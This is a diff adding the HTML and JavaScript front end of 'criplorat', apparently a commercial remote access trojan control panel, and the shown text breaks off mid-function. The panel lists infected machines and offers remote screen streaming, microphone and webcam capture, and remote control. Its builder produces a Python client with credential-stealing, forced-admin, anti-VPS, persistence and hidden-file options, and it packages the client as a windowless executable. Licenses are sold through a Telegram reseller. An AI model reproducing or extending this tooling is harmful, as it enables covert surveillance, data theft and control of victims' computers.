@@ -1,0 +1,1119 @@
+<!DOCTYPE html>
+<html lang="ru" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>criplorat | Control</title>
+<style>
+:root{
+  --bg-wall: #0a0e17;
+  --panel: #11161f;
+  --panel-2: #1a202c;
+  --border: #2a3442;
+  --border-light: #3a4a5c;
+  --text: #c0c8d4;
+  --text-muted: #7a8698;
+  --accent: #4a9eff;
+  --accent-hover: #6ab0ff;
+  --green: #4ad04a;
+  --red: #d04a4a;
+  --font: 'Segoe UI', Tahoma, sans-serif;
+  --font-mono: 'Consolas', 'Courier New', monospace;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%}
+body{
+  font-family:var(--font);font-size:12px;color:var(--text);
+  background:#000 url('windaxp.jpg') center center / cover no-repeat fixed;
+  display:flex;flex-direction:column;overflow:hidden;user-select:none;
+}
+
+/* ===== TOP BAR ===== */
+.topbar{
+  height:32px;background:rgba(17,22,31,0.95);border-bottom:1px solid var(--border);
+  display:flex;align-items:center;padding:0 10px;gap:15px;flex-shrink:0;
+  backdrop-filter: blur(10px);z-index:100;
+}
+.logo{font-weight:bold;font-size:14px;color:#fff;letter-spacing:1px;}
+.logo span{color:var(--accent)}
+.nav-links{display:flex;gap:15px;}
+.nav-link{color:var(--text-muted);cursor:pointer;transition:0.2s;padding:4px 8px;border-radius:4px;}
+.nav-link:hover, .nav-link.active{color:#fff;background:rgba(255,255,255,0.1);}
+.top-toolbar{display:flex;align-items:center;gap:5px;margin-left:auto;}
+.btn-sm{background:var(--panel-2);border:1px solid var(--border);color:var(--text);padding:2px 8px;border-radius:3px;font-size:11px;cursor:pointer;font-family:var(--font);}
+.btn-sm:hover{border-color:var(--accent);color:var(--accent);}
+.btn-sm.active{border-color:var(--accent);color:var(--accent);background:rgba(74,158,255,0.1);}
+.top-dropdown{background:var(--panel-2);border:1px solid var(--border);color:var(--text);padding:2px 5px;border-radius:3px;font-size:11px;font-family:var(--font);outline:none;}
+.top-dropdown:focus{border-color:var(--accent);}
+.stats{color:var(--red);font-weight:bold;font-size:11px;display:flex;gap:10px;align-items:center;}
+
+/* ===== MAIN CONTAINER ===== */
+.main-container{flex:1;display:flex;overflow:hidden;background:rgba(10,14,23,0.85);backdrop-filter: blur(4px);}
+
+/* ===== SIDEBAR LEFT ===== */
+.sidebar-left{width:180px;background:rgba(17,22,31,0.95);border-right:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0;overflow-y:auto;}
+.sidebar-title{font-size:10px;color:var(--text-muted);padding:15px 15px 5px 15px;text-transform:uppercase;letter-spacing:1px;}
+.side-item{display:flex;justify-content:space-between;align-items:center;padding:8px 15px;cursor:pointer;color:var(--text-muted);transition:0.1s;border-left:2px solid transparent;}
+.side-item:hover{color:var(--text);background:rgba(255,255,255,0.03);}
+.side-item.active{color:#fff;background:rgba(74,158,255,0.1);border-left-color:var(--accent);}
+.side-item .count{font-size:10px;color:var(--text-muted);}
+.sidebar-footer{margin-top:auto;border-top:1px solid var(--border);padding:10px 15px;font-size:10px;color:var(--text-muted);line-height:1.6;}
+
+/* ===== CENTER AREA ===== */
+.center-area{flex:1;display:flex;flex-direction:column;min-width:0;}
+.center-toolbar{height:32px;background:rgba(17,22,31,0.95);border-bottom:1px solid var(--border);display:flex;align-items:center;padding:0 10px;gap:5px;flex-shrink:0;flex-wrap:wrap;}
+.viewer{flex:1;position:relative;display:flex;align-items:center;justify-content:center;background:rgba(0,0,0,0.4);margin:15px;border:1px solid var(--border);overflow:hidden;}
+.viewer img{max-width:100%;max-height:100%;object-fit:contain;}
+.no-signal{text-align:center;font-family:var(--font-mono);color:#555;font-size:12px;line-height:1.8;letter-spacing:1px;}
+
+/* ===== SIDEBAR RIGHT ===== */
+.sidebar-right{width:280px;background:rgba(17,22,31,0.95);border-left:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0;}
+.right-header{height:24px;background:var(--panel-2);border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;padding:0 10px;font-size:11px;color:var(--accent);}
+.search-box{padding:10px;}
+.search-box input{width:100%;background:#000;border:1px solid var(--border);color:var(--text);padding:5px 8px;font-family:var(--font);font-size:11px;outline:none;}
+.search-box input:focus{border-color:var(--accent);}
+.right-footer{margin-top:auto;border-top:1px solid var(--border);padding:10px;font-size:10px;color:var(--text-muted);line-height:1.6;}
+
+/* ===== WINDOWS ===== */
+.win{position:fixed;top:60px;left:120px;min-width:320px;min-height:160px;background:var(--panel);border:1px solid var(--border);border-radius:4px;box-shadow:0 4px 20px rgba(0,0,0,0.8);display:flex;flex-direction:column;z-index:10;}
+.win.maximized{top:30px!important;left:0!important;width:100%!important;height:calc(100% - 30px)!important;border-radius:0;z-index:9999;}
+.win.minimized{display:none;}
+.titlebar{height:28px;display:flex;align-items:center;padding:0 10px;gap:8px;background:var(--panel-2);color:var(--text);font-weight:normal;cursor:move;border-radius:4px 4px 0 0;border-bottom:1px solid var(--border);}
+.t-text{flex:1;font-size:11px;color:var(--accent);overflow:hidden;white-space:nowrap;text-overflow:ellipsis;text-transform:uppercase;letter-spacing:1px;}
+.t-btns{display:flex;gap:5px;}
+.tb{width:20px;height:20px;border:none;background:transparent;color:var(--text-muted);font-size:14px;line-height:1;cursor:pointer;display:flex;align-items:center;justify-content:center;border-radius:3px;}
+.tb:hover{background:rgba(255,255,255,0.1);color:#fff;}
+.tb-x:hover{background:var(--red);color:#fff;}
+.win-body{flex:1;display:flex;overflow:auto;background:var(--panel);gap:6px;padding:10px;min-height:0;flex-direction:column;}
+.statusbar{height:24px;background:var(--panel-2);border-top:1px solid var(--border);display:flex;align-items:center;padding:0 10px;font-size:10px;color:var(--text-muted);flex-shrink:0;gap:10px;}
+
+/* Resize handles */
+.rz{position:absolute;z-index:20;}
+.rz-e{top:6px;right:-3px;width:6px;height:calc(100% - 12px);cursor:e-resize;}
+.rz-s{bottom:-3px;left:6px;width:calc(100% - 12px);height:6px;cursor:s-resize;}
+.rz-w{top:6px;left:-3px;width:6px;height:calc(100% - 12px);cursor:w-resize;}
+.rz-n{top:-3px;left:6px;width:calc(100% - 12px);height:6px;cursor:n-resize;}
+.rz-se{bottom:-3px;right:-3px;width:14px;height:14px;cursor:se-resize;}
+.rz-sw{bottom:-3px;left:-3px;width:14px;height:14px;cursor:sw-resize;}
+.rz-ne{top:-3px;right:-3px;width:14px;height:14px;cursor:ne-resize;}
+.rz-nw{top:-3px;left:-3px;width:14px;height:14px;cursor:nw-resize;}
+
+/* Inputs */
+.toolbar{display:flex;align-items:center;gap:6px;padding:6px;background:var(--panel-2);border-bottom:1px solid var(--border);flex-shrink:0;flex-wrap:wrap;}
+.xp-btn{background:var(--panel-2);border:1px solid var(--border);border-radius:3px;padding:4px 12px;font-family:var(--font);font-size:11px;cursor:pointer;color:var(--text);transition:0.1s;}
+.xp-btn:hover{border-color:var(--accent);color:var(--accent);}
+.xp-btn:active{background:#000;}
+.xp-primary{background:rgba(74,158,255,0.1);border-color:var(--accent);color:var(--accent);}
+.xp-inp{border:1px solid var(--border);padding:5px 8px;font-family:var(--font);font-size:11px;width:100%;margin-bottom:5px;background:#000;color:var(--text);border-radius:3px;}
+.xp-inp:focus{outline:1px solid var(--accent);}
+
+/* Tables */
+.listbox-wrap{flex:1;overflow:auto;background:#000;border:1px solid var(--border);margin:6px;border-radius:3px;min-height:0;}
+.xp-table{width:100%;border-collapse:collapse;font-size:11px;background:#000;}
+.xp-table th{background:var(--panel-2);border-bottom:1px solid var(--border);padding:6px 8px;text-align:left;font-weight:normal;color:var(--accent);position:sticky;top:0;}
+.xp-table td{padding:6px 8px;border-bottom:1px solid #1a202c;}
+.xp-table tr:hover{background:rgba(255,255,255,0.05);}
+
+/* Fieldsets / builder */
+fieldset{border:1px solid var(--border);padding:10px;margin-bottom:10px;background:var(--panel-2);border-radius:3px;}
+legend{padding:0 5px;font-weight:bold;color:var(--accent);font-size:11px;}
+fieldset label{display:flex;align-items:center;gap:8px;margin-bottom:8px;font-size:11px;color:var(--text-muted);flex-wrap:wrap;}
+fieldset label input,fieldset label select{flex:1;min-width:100px;padding:4px;border:1px solid var(--border);font-family:var(--font);font-size:11px;background:#000;color:var(--text);outline:none;}
+fieldset label input:focus,fieldset label select:focus{border-color:var(--accent);}
+.builder-grid{display:flex;gap:10px;flex-wrap:wrap;flex:1;padding:10px;overflow-y:auto;}
+.builder-grid fieldset{flex:1;min-width:220px;}
+.builder-footer{display:flex;align-items:center;gap:10px;padding:10px;border-top:1px solid var(--border);}
+.instructions{background:#000;border:1px solid var(--border);padding:10px;margin:10px;font-size:11px;line-height:1.6;color:var(--text-muted);border-radius:3px;}
+.instructions h4{color:var(--accent);margin-bottom:5px;}
+.instructions pre,.instructions code{background:var(--panel-2);padding:8px;border:1px solid var(--border);font-family:var(--font-mono);font-size:11px;display:block;margin:5px 0;white-space:pre-wrap;word-break:break-all;user-select:all;color:var(--text);}
+
+.term{flex:1;background:#000;color:var(--text);font-family:var(--font-mono);font-size:11px;padding:10px;overflow:auto;border:1px solid var(--border);white-space:pre-wrap;word-break:break-all;min-height:0;border-radius:3px;}
+.media-panel{flex:1;background:#000;border:1px solid var(--border);display:flex;align-items:center;justify-content:center;overflow:hidden;min-height:160px;border-radius:3px;}
+.media-panel img{max-width:100%;max-height:100%;object-fit:contain;}
+.drop-zone{flex:1;border:2px dashed var(--border);display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px;cursor:pointer;background:#000;text-align:center;color:var(--text-muted);border-radius:3px;}
+.drop-zone:hover{border-color:var(--accent);color:var(--accent);}
+
+.shop-row{display:flex;gap:10px;flex-wrap:wrap;}
+.shop-card{flex:1;min-width:140px;background:#000;border:1px solid var(--border);padding:15px;text-align:center;border-radius:3px;}
+.shop-card h3{color:var(--accent);margin-bottom:5px;}
+.shop-card b{color:var(--green);font-size:14px;}
+
+/* Modals */
+.xp-modal{position:fixed;inset:0;background:rgba(0,0,0,0.7);z-index:5000;display:flex;align-items:center;justify-content:center;backdrop-filter:blur(3px);}
+.xp-dialog{background:var(--panel);border:1px solid var(--border);border-radius:4px;min-width:300px;max-width:90vw;box-shadow:0 10px 30px rgba(0,0,0,0.9);display:flex;flex-direction:column;}
+.xp-dialog-body{padding:15px;}
+.xp-dialog-foot{padding:10px;display:flex;gap:10px;justify-content:flex-end;border-top:1px solid var(--border);}
+.xp-dialog .titlebar{cursor:default;background:var(--panel-2);}
+
+@media(max-width:768px){
+  .sidebar-left,.sidebar-right{display:none;}
+  .win{top:40px!important;left:0!important;width:100%!important;height:calc(100% - 40px)!important;border-radius:0;}
+}
+</style>
+</head>
+<body>
+
+<!-- TOP BAR -->
+<div class="topbar">
+  <div class="logo">criplorat</div>
+  <div class="nav-links">
+    <div class="nav-link active" onclick="openWindow('users')">юзеры</div>
+    <div class="nav-link" onclick="openWindow('build')">билдер</div>
+    <div class="nav-link" onclick="openWindow('forum')">форум</div>
+    <div class="nav-link" onclick="openWindow('profile')">профиль</div>
+    <div class="nav-link" onclick="openWindow('keys')">лицензии</div>
+    <div class="nav-link" onclick="openWindow('admin_panel')" id="navAdmin" style="display:none;color:var(--red)">админ</div>
+  </div>
+  <div class="top-toolbar">
+    <div class="stats"><span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:normal;">классика</span></div>
+    <select class="top-dropdown"><option>старая</option></select>
+    <select class="top-dropdown"><option>дирик</option></select>
+    <button class="btn-sm" onclick="openWindow('profile')">_</button>
+    <button class="btn-sm" onclick="openWindow('profile')">□</button>
+    <button class="btn-sm" style="color:var(--red); border-color:var(--red);" onclick="openWindow('profile')">×</button>
+  </div>
+</div>
+
+<!-- MAIN LAYOUT -->
+<div class="main-container">
+  
+  <!-- LEFT SIDEBAR -->
+  <div class="sidebar-left">
+    <div class="sidebar-title">пульт</div>
+    <div class="side-item active" onclick="openWindow('users'); setSideActive(this)">
+      <span>юзеры</span>
+      <span class="count" id="leftVictimCount">0</span>
+    </div>
+    
+    <div class="sidebar-title">инструменты</div>
+    <div class="side-item" onclick="openWindow('build'); setSideActive(this)"><span>билдер</span><span class="count">2</span></div>
+    <div class="side-item" onclick="openWindow('forum'); setSideActive(this)"><span>форум</span><span class="count">3</span></div>
+    <div class="side-item" onclick="openWindow('keys'); setSideActive(this)"><span>лицензии</span><span class="count">4</span></div>
+    <div class="side-item" onclick="openWindow('subs'); setSideActive(this)"><span>подписки</span><span class="count">5</span></div>
+    
+    <div class="sidebar-title">система</div>
+    <div class="side-item" onclick="openWindow('profile'); setSideActive(this)"><span>профиль</span><span class="count">6</span></div>
+    <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)" id="leftAdmin" style="display:none;"><span style="color:var(--red)">админ</span><span class="count">7</span></div>
+
+    <div class="sidebar-footer">
+      1 — юзеры · 2-9 — панели<br>
+      esc — назад
+    </div>
+  </div>
+
+  <!-- CENTER VIEWER -->
+  <div class="center-area">
+    <div class="center-toolbar">
+      <button class="btn-sm active" onclick="safeCmd('admin_on', this)">управление</button>
+      <button class="btn-sm" onclick="startMic(); this.classList.toggle('active')">микрофон</button>
+      <button class="btn-sm" onclick="safeCmd('sound_on', this)">звук пк</button>
+      <button class="btn-sm" onclick="safeCmd('webcam_on', this)">вебка</button>
+      <button class="btn-sm">— fps</button>
+      <select class="top-dropdown"><option>RES 1280p</option></select>
+      <select class="top-dropdown"><option>FPS 30</option></select>
+      <select class="top-dropdown"><option>линк авто</option></select>
+      <button class="btn-sm" onclick="startStream()">старт</button>
+      <button class="btn-sm" onclick="stopStream()">стоп</button>
+      <button class="btn-sm" onclick="document.getElementById('viewer').requestFullscreen()">фулскрин</button>
+    </div>
+    <div class="viewer" id="viewer">
+      <div class="no-signal" id="noSignal">
+        <div style="font-size:24px;margin-bottom:10px;">~</div>
+        <div>нет сигнала</div>
+        <div>пк не выбран</div>
+      </div>
+      <img id="screenImg" style="display:none;" alt="">
+    </div>
+  </div>
+
+  <!-- RIGHT SIDEBAR -->
+  <div class="sidebar-right">
+    <div class="right-header">
+      <span>юзеры</span>
+      <span id="victimCount" style="background:var(--panel);padding:2px 6px;border-radius:10px;">0</span>
+    </div>
+    <div class="search-box">
+      <input type="text" id="searchClient" placeholder="ПОИСК ПО ИМЕНИ" oninput="filterClientList()">
+    </div>
+    <div style="flex:1;overflow-y:auto;padding:0 10px;" id="clientListRight"></div>
+    <div class="right-footer">
+      клик — подключиться к пк<br>
+      передать пк: профиль или тулбар
+    </div>
+  </div>
+</div>
+
+<!-- WINDOWS -->
+<div class="win" id="win-users" style="display:none;">
+  <div class="titlebar"><span class="t-text">User list</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0">
+    <div class="toolbar">
+      <button class="xp-btn xp-primary" id="btnFilterOnline" onclick="setClientFilter('online', this)">online</button>
+      <button class="xp-btn" id="btnFilterAll" onclick="setClientFilter('all', this)">all</button>
+      <span style="margin-left:auto">Target: <b id="targetName">-</b></span>
+      <span id="wsStatus" style="color:var(--accent);font-weight:bold">loading…</span>
+    </div>
+    <div class="listbox-wrap">
+      <table class="xp-table"><thead><tr><th>Name</th><th>Owner</th><th>Status</th><th>Action</th></tr></thead><tbody id="clientBody"></tbody></table>
+    </div>
+  </div>
+  <div class="statusbar"><span>Готово</span><span id="statusUsers" style="margin-left:auto">0 объектов</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-build" style="display:none;">
+  <div class="titlebar"><span class="t-text">Builder</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0">
+    <div class="builder-grid">
+      <fieldset><legend>Основное</legend>
+        <label>Name: <input id="b_name" value="client"></label>
+        <label>Mutex: <input id="b_mutex" value="KARAR_TEMP"></label>
+        <label>Comment: <input id="b_comment" value="comment"></label>
+        <label><input type="checkbox" id="b_antivps"> Anti-VPS</label>
+        <label>Extension: <select id="b_ext"><option value="py">.py</option></select></label>
+        <label>Stub: <select id="b_stub" onchange="toggleBuildType()"><option value="python">PYTHON</option><option value="cpp" disabled>C++ (Soon)</option><option value="golang" disabled>GOLANG (Soon)</option></select></label>
+      </fieldset>
+      <fieldset><legend>Поведение</legend>
+        <label>Auto Steal: <select><option>Once</option></select></label>
+        <label>Force admin: <select><option>Normal</option></select></label>
+        <label>Install: <select><option>Random</option></select></label>
+        <label>Autorun System: <select><option>Service + Scheduler</option></select></label>
+        <label>Autorun User: <select><option>Scheduler</option></select></label>
+        <label>Copy count: <input type="number" value="2" style="width:60px"></label>
+        <label><input type="checkbox"> Hide files</label>
+      </fieldset>
+    </div>
+    <div class="builder-footer">
+      <button class="xp-btn xp-primary" id="btnCreateBuild" onclick="createBuild()">Create</button>
+      <span id="buildStatus" style="font-weight:bold;color:var(--accent)"></span>
+    </div>
+    <div class="instructions" id="pythonInstructions" style="display:none">
+      <h4>Инструкция по запуску (Python)</h4>
+      <p>1. Установи <b>Python 3.15.2</b> с python.org (галочка "Add Python to PATH").</p>
+      <p>2. Установи зависимости:</p>
+      <pre>pip install websockets opencv-python numpy mss pywin32 pyinstaller sounddevice</pre>
+      <p>3. Запуск: <code>python имя_файла.py</code></p>
+      <p>4. EXE: <code>pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --hidden-import=tkinter --name "client" имя_файла.py</code></p>
+    </div>
+  </div>
+  <div class="statusbar"><span>Builder</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-forum" style="display:none;">
+  <div class="titlebar"><span class="t-text">Forum / Info</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0">
+    <div class="toolbar"><span id="forumUsername" style="color:var(--accent)">Loading…</span><button class="xp-btn" style="margin-left:auto" onclick="openNewThreadModal()">+ New Thread</button></div>
+    <div id="info-thread-list-wrap" style="flex:1;overflow-y:auto;padding:10px"></div>
+    <div id="info-thread-view" style="display:none;flex-direction:column;flex:1;padding:10px;overflow-y:auto">
+      <button class="xp-btn" onclick="closeThreadView()" style="align-self:flex-start;margin-bottom:10px">← Back</button>
+      <div id="tvTitle" style="font-weight:bold;color:var(--accent);font-size:14px"></div>
+      <div id="tvMeta" style="color:var(--text-muted);margin-bottom:10px;border-bottom:1px solid var(--border);padding-bottom:5px"></div>
+      <div id="tvContent" style="white-space:pre-wrap"></div>
+    </div>
+  </div>
+  <div class="statusbar"><span>Forum</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-keys" style="display:none;">
+  <div class="titlebar"><span class="t-text">Licenses</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:10px;overflow-y:auto">
+    <fieldset><legend>Reseller contacts</legend>
+      <p style="color:var(--red);font-weight:bold;margin-bottom:10px;">Покупай только у официальных реселлеров.</p>
+      <p><b>WebKaraTeam</b> — Telegram: <a href="https://t.me/WebKaraTeam" target="_blank" style="color:var(--accent)">@WebKaraTeam</a></p>
+    </fieldset>
+    <fieldset id="adminKeyPanel" style="display:none;"><legend>Generate Keys (Admin)</legend>
+      <div style="display:flex;gap:10px;margin-bottom:10px">
+        <button class="xp-btn" onclick="genKey(1)">1 Day</button>
+        <button class="xp-btn" onclick="genKey(7)">7 Days</button>
+        <button class="xp-btn" onclick="genKey(30)">30 Days</button>
+      </div>
+      <div id="keysList"></div>
+    </fieldset>
+  </div>
+  <div class="statusbar"><span>Licenses</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-profile" style="display:none;">
+  <div class="titlebar"><span class="t-text">Settings</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="display:flex;flex-wrap:wrap;gap:10px;overflow-y:auto">
+    <fieldset style="flex:1;min-width:220px"><legend>Account</legend>
+      <p style="margin-bottom:10px">Login: <b id="pUsername" style="color:var(--accent)">-</b></p>
+      <p style="margin-bottom:15px">Role: <span id="pRole">-</span></p>
+      <button class="xp-btn" onclick="doLogout()">Log out</button>
+    </fieldset>
+    <fieldset style="flex:1;min-width:260px"><legend>Appearance</legend>
+      <label>Accent: <input type="color" id="settingAccent" value="#4a9eff"></label>
+      <label>Background: <input type="color" id="settingBg" value="#0a0e17"></label>
+      <label>Background photo: <input type="file" id="bgUpload" accept="image/*" onchange="handleBgUpload(event)"></label>
+      <button class="xp-btn" onclick="clearBgImage()">Remove Image</button>
+      <hr style="margin:10px 0;border:none;border-top:1px solid var(--border)">
+      <div style="margin-bottom:5px">Gradient Builder</div>
+      <label>Color 1: <input type="color" id="gradColor1" value="#4a9eff"></label>
+      <label>Color 2: <input type="color" id="gradColor2" value="#0a0e17"></label>
+      <label>Angle: <span id="gradAngleVal">45</span>° <input type="range" id="gradAngle" min="0" max="360" value="45" oninput="updateGradientPreview()"></label>
+      <div style="display:flex;gap:10px;margin-top:10px">
+        <button class="xp-btn xp-primary" onclick="saveTheme()">Save Theme</button>
+        <button class="xp-btn" onclick="resetTheme()">Reset</button>
+      </div>
+    </fieldset>
+  </div>
+  <div class="statusbar"><span>Settings</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-admin_panel" style="display:none;">
+  <div class="titlebar"><span class="t-text">Admin Panel</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="overflow:auto">
+    <table class="xp-table"><thead><tr><th>Username</th><th>Role</th><th>Expires At</th><th>Status</th><th>Actions</th></tr></thead><tbody id="adminUserBody"></tbody></table>
+  </div>
+  <div class="statusbar"><span>Admin</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<div class="win" id="win-subs" style="display:none;">
+  <div class="titlebar"><span class="t-text">Subscriptions</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="overflow-y:auto">
+    <fieldset><legend>Activate key</legend>
+      <p style="color:var(--red);font-size:11px;margin-bottom:10px">Не активируй ключи из неофициальных источников.</p>
+      <input id="actKey" placeholder="activation key" class="xp-inp">
+      <input id="actPwd" type="password" placeholder="your password" class="xp-inp">
+      <button class="xp-btn xp-primary" onclick="activateSub()">Activate</button>
+    </fieldset>
+    <fieldset><legend>Shop</legend>
+      <div class="shop-row">
+        <div class="shop-card"><h3>CORE</h3><p>basic subscription</p><b>$16</b></div>
+        <div class="shop-card"><h3>PRO</h3><p>professional</p><b>$48</b></div>
+      </div>
+    </fieldset>
+  </div>
+  <div class="statusbar"><span>Subscriptions</span></div>
+  <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
+</div>
+
+<!-- Modals -->
+<div id="accountsModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
+  <div class="titlebar"><span class="t-text">Accounts</span><div class="t-btns"><button class="tb tb-x" onclick="closeAccountsModal()">×</button></div></div>
+  <div class="xp-dialog-body"><div id="accUsername">-</div></div>
+  <div class="xp-dialog-foot"><button class="xp-btn xp-primary" onclick="closeAccountsModal()">OK</button></div>
+</div></div>
+
+<div id="newThreadModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
+  <div class="titlebar"><span class="t-text">New Thread</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
+  <div class="xp-dialog-body">
+    <input id="newThreadTitle" class="xp-inp" placeholder="Title…">
+    <textarea id="newThreadContent" class="xp-inp" style="height:100px" placeholder="Content…"></textarea>
+  </div>
+  <div class="xp-dialog-foot"><button class="xp-btn xp-primary" onclick="createNewThread()">Post</button><button class="xp-btn" onclick="closeNewThreadModal()">Cancel</button></div>
+</div></div>
+
+<script>
+/* ============================================================
+   criplorat control — plain <script>, works on file:// and http://
+   ============================================================ */
+
+/* ---------- helpers ---------- */
+function $(id){ return document.getElementById(id); }
+function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
+function showBlock(id){ var el = $(id); if (el) el.style.display = 'block'; }
+function showFlex(id){ var el = $(id); if (el) el.style.display = 'flex'; }
+function escapeHtml(s){
+  return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){
+    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m];
+  });
+}
+
+/* ---------- state ---------- */
+var ws = null;
+var currentClient = null;
+var meUsername = 'local';
+var meRole = 'user';
+var lastClientsData = [];
+var clientFilter = 'online';
+var pendingFrameOwner = {};
+var pendingMicOwner = {};
+var audioCtx = null;
+var isMicPlaying = false;
+var zTop = 10;
+var firebaseDb = null;
+var firebaseLoading = false;
+var infoThreadsCache = [];
+var threadPosting = false;
+
+function isOnline(c){
+  return c.online === true || c.online === 1 || c.online === '1' ||
+         c.online === 'true' || c.online === undefined;
+}
+
+/* ---------- window manager ---------- */
+function bringToFront(win){ win.style.zIndex = ++zTop; }
+
+window.openWindow = function(name){
+  var win = $('win-' + name);
+  if (!win) { console.warn('openWindow: no #win-' + name); return; }
+  win.style.display = 'flex';
+  win.classList.remove('minimized');
+  if (!win.dataset.placed) {
+    var off = ((zTop - 10) % 6) * 24;
+    win.style.top = (60 + off) + 'px';
+    win.style.left = (120 + off) + 'px';
+    win.dataset.placed = '1';
+  }
+  bringToFront(win);
+  if (name === 'admin_panel') loadAdminUsers();
+  if (name === 'keys' && meRole === 'admin') loadKeys();
+  if (name === 'forum') loadForum();
+};
+window.closeWindow = function(name){
+  var win = $('win-' + name); if (win) win.style.display = 'none';
+};
+window.setSideActive = function(el){
+  document.querySelectorAll('.sidebar-left .side-item').forEach(function(i){ i.classList.remove('active'); });
+  if (el) el.classList.add('active');
+};
+
+/* ---------- drag & resize ---------- */
+var dragWin = null, dragX = 0, dragY = 0;
+document.addEventListener('mousedown', function(e){
+  var tb = e.target.closest('.titlebar');
+  if (!tb || e.target.closest('.tb')) return;
+  var w = tb.parentElement;
+  if (!w || !w.classList.contains('win') || w.classList.contains('maximized')) return;
+  dragWin = w;
+  var r = w.getBoundingClientRect();
+  dragX = e.clientX - r.left; dragY = e.clientY - r.top;
+  bringToFront(w);
+  document.body.style.cursor = 'move';
+});
+document.addEventListener('mousemove', function(e){
+  if (!dragWin) return;
+  dragWin.style.left = Math.max(0, Math.min(window.innerWidth - 100, e.clientX - dragX)) + 'px';
+  dragWin.style.top = Math.max(0, Math.min(window.innerHeight - 100, e.clientY - dragY)) + 'px';
+});
+document.addEventListener('mouseup', function(){ dragWin = null; document.body.style.cursor = ''; });
+
+var rzWin = null, rzDir = '', rzStartX = 0, rzStartY = 0, rzStartRect = null;
+document.querySelectorAll('.rz').forEach(function(h){
+  h.addEventListener('mousedown', function(e){
+    e.stopPropagation(); e.preventDefault();
+    var w = h.closest('.win');
+    if (!w || w.classList.contains('maximized')) return;
+    rzWin = w;
+    rzDir = Array.from(h.classList).find(function(c){ return c.indexOf('rz-') === 0; }).replace('rz-','');
+    rzStartX = e.clientX; rzStartY = e.clientY;
+    var r = w.getBoundingClientRect();
+    rzStartRect = { l:r.left, t:r.top, w:r.width, h:r.height };
+    bringToFront(w);
+    document.body.style.cursor = getComputedStyle(h).cursor;
+    document.addEventListener('mousemove', onResize);
+    document.addEventListener('mouseup', endResize);
+  });
+});
+function onResize(e){
+  if (!rzWin || !rzStartRect) return;
+  var dx = e.clientX - rzStartX, dy = e.clientY - rzStartY;
+  var minW = 280, minH = 140;
+  var l = rzStartRect.l, t = rzStartRect.t, w = rzStartRect.w, h = rzStartRect.h;
+  if (rzDir.indexOf('e') >= 0) w = Math.max(minW, w + dx);
+  if (rzDir.indexOf('s') >= 0) h = Math.max(minH, h + dy);
+  if (rzDir.indexOf('w') >= 0) { var nw = Math.max(minW, w - dx); l += (w - nw); w = nw; }
+  if (rzDir.indexOf('n') >= 0) { var nh = Math.max(minH, h - dy); t += (h - nh); h = nh; }
+  rzWin.style.left = l + 'px'; rzWin.style.top = t + 'px';
